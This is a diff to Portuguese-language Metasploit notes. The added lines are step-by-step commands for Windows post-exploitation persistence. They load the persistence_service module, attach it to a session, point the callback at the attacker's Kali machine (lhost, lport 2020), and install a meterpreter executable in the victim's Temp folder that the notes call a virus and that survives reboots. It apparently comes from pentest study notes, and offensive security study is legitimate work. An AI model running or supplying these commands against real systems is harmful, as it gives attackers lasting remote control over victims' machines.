@@ -212,7 +212,25 @@ set lhost (ip do kali)
 set lport 4444
 exploit  
 background
-use exploit/windows/                          #exploit que cria um conexão permanente com o host alvo 
+use exploit/windows/local/persistence_service  #exploit que cria um conexão permanente com o host alvo 
+#através de um executável rodando no arquivo temporário que não excluir quando o host reinicia.
+show options
+sessions
+set lhost (ip do kali)
+set lport 2020
+# talvez será necessário o procedimento para escalar privilégios, após isso use o persistenece
+# com o comando abaixo
+use exploit/windows/local/persistence_service
+sessions
+set session x # escolha a sessão para configura-la
+set lhost (ip do kali)
+set lport 2020
+exploit  #se de certo nos logs irão mostrar em qual local o meterpreter está rodando
+# C:\Users\Maria\Appdata\Local|Temp\GYQLK.exe  (GYQLK.exe é o vírus que roda nos arquivos temporários)
+
+
+
+
 
 
 
